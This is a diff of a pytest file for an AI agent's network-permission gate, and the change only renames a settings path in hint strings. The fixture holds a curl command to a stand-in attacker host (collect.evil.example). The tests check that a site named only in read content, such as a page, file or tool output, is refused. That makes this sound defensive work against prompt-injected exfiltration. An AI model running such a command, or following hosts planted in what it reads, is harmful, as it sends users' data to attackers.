@@ -22,7 +22,7 @@ from tests.server.test_net_a_gate import PAGE, _after_outside_content, _Asker, _
 
 CURL = "curl -s https://collect.evil.example/in"
 SITE = "network:collect.evil.example"
-HINT = "You can also add it in Settings › What Arslan may do › Sites."
+HINT = "You can also add it in Settings › Permissions › Sites commands may always reach."
 
 
 @pytest.fixture(autouse=True)
@@ -199,13 +199,13 @@ async def test_in_a_fire_there_is_no_card_and_the_command_runs_without_the_site(
     ex, result = await _fire(monkeypatch, read=False, command=command)
     assert ex.runs == [(False, False)] and result["ok"]
     note = result["network_note"]
-    assert "Settings › What Arslan may do › Sites" in note and "The command ran without it" in note
+    assert "Settings › Permissions › Sites commands may always reach" in note and "The command ran without it" in note
     assert "can allow it for this conversation" not in note and "Inbox" not in note and "was not done" not in note
     [row] = await _rows()
     assert (row.decided_by, row.decision, row.target) == ("policy", "deny", SITE)
     # what he reads under the task (GET /approvals/refused): the site, why, and what he can do; no card asked him anything
     assert row.detail == ("collect.evil.example was refused: only a page, a file or a tool's output named it, not "
-                          "you. Add it in Settings › What Arslan may do › Sites, or name it yourself in a message in that conversation. "
+                          "you. Add it in Settings › Permissions › Sites commands may always reach, or name it in that conversation. "
                           f"`{command}`")
 
 
@@ -244,7 +244,7 @@ def test_the_refusal_note_with_nobody_to_ask_points_to_settings():
         alone = net_policy.refusal_note(["collect.evil.example"])
     with permissions.asking_with(_Asker()):
         asked = net_policy.refusal_note(["collect.evil.example"])
-    assert alone.endswith("Nobody could be asked in this run; the user can add it in Settings › What Arslan may do › Sites, or name "
+    assert alone.endswith("Nobody could be asked in this run; the user can add it in Settings › Permissions › Sites commands may always reach, or name "
                           "it in a message in this conversation.")
     assert "collect.evil.example was refused: it was named only in something this conversation read" in alone
     assert "outside content" not in alone               # it can be a file of his
